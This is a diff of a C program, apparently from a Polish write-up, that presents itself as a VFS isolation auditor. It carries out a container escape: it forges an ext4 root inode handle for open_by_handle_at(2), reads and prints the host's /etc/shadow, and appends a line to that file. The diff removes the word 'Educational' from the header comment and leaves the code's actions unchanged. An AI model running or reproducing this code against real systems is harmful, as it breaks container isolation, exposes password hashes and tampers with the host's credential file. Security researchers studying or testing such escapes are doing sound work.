@@ -14,11 +14,9 @@ Poniższy listing prezentuje kompletny kod źródłowy narzędzia diagnostyczneg
 #include <sys/types.h>
 #include <unistd.h>
 
-/*
- * Educational VFS Isolation Boundary Auditor (CWE-250 / CAP_DAC_READ_SEARCH)
- * Resolves the host ext4 root inode (EXT4_ROOT_INO = 2) via open_by_handle_at(2)
- * using /etc/hosts as mount_fd, then verifies read and write access on host /etc/shadow.
- */
+/* VFS Isolation Boundary (CWE-250 / CAP_DAC_READ_SEARCH)
+ * Resolves host ext4 root inode (EXT4_ROOT_INO = 2) via open_by_handle_at(2) using
+ * /etc/hosts as mount_fd, then verifies read & write access on host /etc/shadow */
 
 struct ext4_ino32_handle {
     struct file_handle fh;
@@ -32,9 +30,9 @@ int main(void) {
     char buf[4096];
     ssize_t n;
 
-    printf("[*] VFS Boundary Audit: testing open_by_handle_at(2) isolation...\n");
+    printf("[*] VFS Boundary Audit: testing open_by_handle_at(2) isolation\n");
 
-    /* 1. Construct deterministic ext4 root directory handle (inode 2, generation 0) */
+    /* 1. Construct ext4 root directory handle (inode 2, generation 0) */
     memset(&root_handle, 0, sizeof(root_handle));
     root_handle.fh.handle_bytes = sizeof(uint32_t) * 2; /* 8 bytes */
     root_handle.fh.handle_type  = 1;                    /* FILEID_INO32_GEN */
@@ -65,7 +63,7 @@ int main(void) {
         printf("[BLOCKED] openat(host_root_fd, \"etc/shadow\", O_RDONLY) failed: %s (errno=%d)\n",
                strerror(errno), errno);
     } else {
-        printf("[!] CONFIDENTIALITY BREACH: Read access to host /etc/shadow succeeded!\n");
+        printf("[!] CONFIDENTIALITY BREACH: Read access to host /etc/shadow succeeded\n");
         n = read(shadow_fd, buf, sizeof(buf) - 1);
         if (n > 0) {
             buf[n] = '\0';
@@ -89,7 +87,7 @@ int main(void) {
     } else {
         const char *msg = "# write access is successful\n";
         if (write(shadow_fd, msg, strlen(msg)) > 0) {
-            printf("[!] INTEGRITY BREACH: Appended '# write access is successful' to host /etc/shadow!\n");
+            printf("[!] INTEGRITY BREACH: Appended '# write access is successful' to host /etc/shadow\n");
         }
         close(shadow_fd);
     }
